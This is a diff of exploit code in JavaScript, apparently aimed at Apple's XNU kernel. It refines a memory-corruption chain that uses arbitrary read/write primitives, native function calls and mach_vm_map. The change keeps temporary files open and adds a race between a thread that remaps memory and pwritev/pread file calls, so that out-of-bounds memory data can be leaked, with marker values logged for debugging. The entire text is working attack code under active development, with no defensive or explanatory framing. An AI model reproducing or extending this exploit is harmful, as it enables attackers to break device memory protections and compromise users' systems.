@@ -791,10 +791,10 @@
     write_fd = open(write_file_path, 0x2n);
     LOG("[+] read_fd: " + read_fd.hex());
     LOG("[+] write_fd: " + write_fd.hex());
-    remove(read_file_path);
-    remove(write_file_path);
-    fcntl(read_fd, 48n, 1n);
-    fcntl(write_fd, 48n, 1n);
+    // remove(read_file_path);   // keep file for VFS race (pwritev/pread)
+    // remove(write_file_path);
+    // fcntl(read_fd, 48n, 1n);
+    // fcntl(write_fd, 48n, 1n);
   }
   function pe_init() {
     uwrite64(_marker_surface + 0x3F08n, 0x5049303100000000n); // "PI01\0\0\0\0"
@@ -1451,22 +1451,42 @@
         uwrite64(_marker_surface + 0x3F28n, 0x4d41503200000000n); // "MAP2"
         // DIAG: store mo_read_addr for debugging
         uwrite64(_marker_surface + 0x3F50n, mo_read_addr);
-        // 5. Read MO page — check if it has non-marker data
-        uwrite64(_marker_surface + 0x3F10n, 0x4447303100000000n); // "DG01" — before uread64
-        let read_target = mo_read_addr + oob_offset;
-        uwrite64(_marker_surface + 0x3F48n, read_target); // store the address being read
-        let diag_first_val = uread64(read_target);
-        uwrite64(_marker_surface + 0x3F10n, 0x4447303200000000n + diag_first_val); // "DG02"+val
+        // 5. VFS race diagnostic: spawn_overwrite_thread + pwritev + pread
+        uwrite64(_marker_surface + 0x3F10n, 0x4447303100000000n); // "DG01"
+        uwrite64(iov + 0x00n, pc_address + oob_offset);
+        uwrite64(iov + 0x08n, oob_size);
+        uwrite64(pc_address + oob_offset, random_marker);
+        // Spawn tcall thread: nanosleep → mach_vm_map(FIXED|OVERWRITE, pc_address, MO)
+        let race_thread = spawn_overwrite_thread(memory_object, 0n);
+        if (race_thread == 0n) {
+          uwrite64(_marker_surface + 0x3F10n, 0x4552523030000000n); // "ERR00"
+          mach_port_deallocate(mach_task_self(), memory_object);
+          continue;
+        }
+        // Main thread: pwritev from pc_address to file (race with thread)
+        let w = pwritev(read_fd, iov, 1n, oob_offset);
+        fcall(PTHREAD_DETACH, race_thread);
+        usleep(10000n); // 10ms — wait for tcall thread
+        fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
+        fcall(FREE, _cleanup_attr);
+        // Restore pc_address
+        kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+        uwrite64(_marker_surface + 0x3F48n, w);
+        uwrite64(_marker_surface + 0x3F10n, 0x5646533200000000n); // "VFS2" — pwritev + restore done
+        // Read MO data from file via pread
+        let _vr = calloc(1n, oob_size);
+        let _pr = pread(read_fd, _vr, oob_size, oob_offset);
+        let diag_first_val = uread64(_vr);
+        free(_vr);
         uwrite64(_marker_surface + 0x3F48n, diag_first_val);
-        uwrite64(_marker_surface + 0x3F10n, 0x4447303300000000n); // "DG03" — after write to 0x3F48
+        uwrite64(_marker_surface + 0x3F10n, 0x5646533300000000n); // "VFS3" — pread result
         if (diag_first_val != random_marker) {
-          uwrite64(_marker_surface + 0x3F10n, 0x5244324b00000000n); // "RD2K" — found data
+          uwrite64(_marker_surface + 0x3F10n, 0x5244324b00000000n); // "RD2K"
           LOG("[+] VFS race found non-marker data! val=" + diag_first_val.hex());
         } else {
           uwrite64(_marker_surface + 0x3F10n, 0x4d524b3200000000n); // "MRK2"
-          LOG("[i] VFS race: MO page still has random_marker");
         }
-        uwrite64(_marker_surface + 0x3F10n, 0x4447303400000000n); // "DG04" — after conditional
+        uwrite64(_marker_surface + 0x3F10n, 0x4447303400000000n); // "DG04"
         // Restore: deallocate the MO mapping (pc_address was never touched)
         kr = mach_vm_deallocate(mach_task_self(), mo_read_addr, map_size);
         uwrite64(_marker_surface + 0x3F08n, 0x4445414c00000000n + (s << 40n)); // "DEAL<s>\0\0"
